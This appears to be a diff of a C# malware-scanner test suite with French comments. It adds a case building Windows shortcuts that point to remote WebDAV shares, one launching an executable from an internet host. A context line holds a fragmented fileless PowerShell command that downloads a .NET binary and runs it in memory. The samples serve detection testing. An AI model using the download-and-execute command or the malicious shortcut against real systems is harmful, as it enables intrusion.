@@ -168,6 +168,33 @@ internal static class ScriptEmulatorTests
             "Atelier.lnk", lo);
         truth($"Raccourcis : raccourci ordinaire ({calm.Score})", calm.Verdict == Verdict.Clean, "aucun avis");
 
+        // Cible rangée sur un autre ordinateur (bloc réseau du format) : serveur d'Internet ou partage de l'entreprise.
+        static byte[] Remote(string share, string rest)
+        {
+            byte[] s = Encoding.Latin1.GetBytes(share + "\0"), r = Encoding.Latin1.GetBytes(rest + "\0");
+            using var ms = new MemoryStream();
+            var w = new BinaryWriter(ms);
+            w.Write(0x4C);
+            w.Write(new Guid("00021401-0000-0000-C000-000000000046").ToByteArray());
+            w.Write(2u);
+            w.Write(new byte[0x4C - 0x18]);
+            foreach (int v in new[] { 0x1C + 0x14 + s.Length + r.Length, 0x1C, 2, 0, 0, 0x1C, 0x1C + 0x14 + s.Length, 0x14 + s.Length, 2, 0x14, 0, 0x20000 })
+            {
+                w.Write(v);
+            }
+
+            w.Write(s);
+            w.Write(r);
+            w.Write(0);
+            return ms.ToArray();
+        }
+
+        var webDav = engine.ScanBuffer(Remote(@"\\essai.exemple.invalid@SSL\DavWWWRoot", @"facture\facture.exe"), "facture.lnk", lo);
+        var office = engine.ScanBuffer(Remote(@"\\serveur01\commun", @"logiciels\compta.exe"), "Compta.lnk", lo);
+        var nas = engine.ScanBuffer(Remote(@"\\nas.exemple.invalid@5006\DavWWWRoot", @"photos\noel.jpg"), "Photos.lnk", lo);
+        truth($"Raccourcis : programme rangé sur un serveur d'Internet ({webDav.Score}, entreprise {office.Score})", webDav.Verdict == Verdict.Malicious && office.Verdict == Verdict.Clean && nas.Verdict == Verdict.Clean,
+            "bloqué ; le partage d'une entreprise et les photos d'un serveur personnel sont permis");
+
         // 11. PowerShell en clair qui télécharge un programme .NET et le charge en mémoire, sans fichier.
         string fileless = S("$r = Invoke-Web", "Request ", url, "x.bin -UseBasicParsing\r\n[System.Reflection.Asse", "mbly]::Lo", "ad($r.Content).EntryPoint.Inv", "oke($null, $null)\r\n");
         var fr = engine.ScanBuffer(Encoding.UTF8.GetBytes(fileless), "outil.ps1", lo);
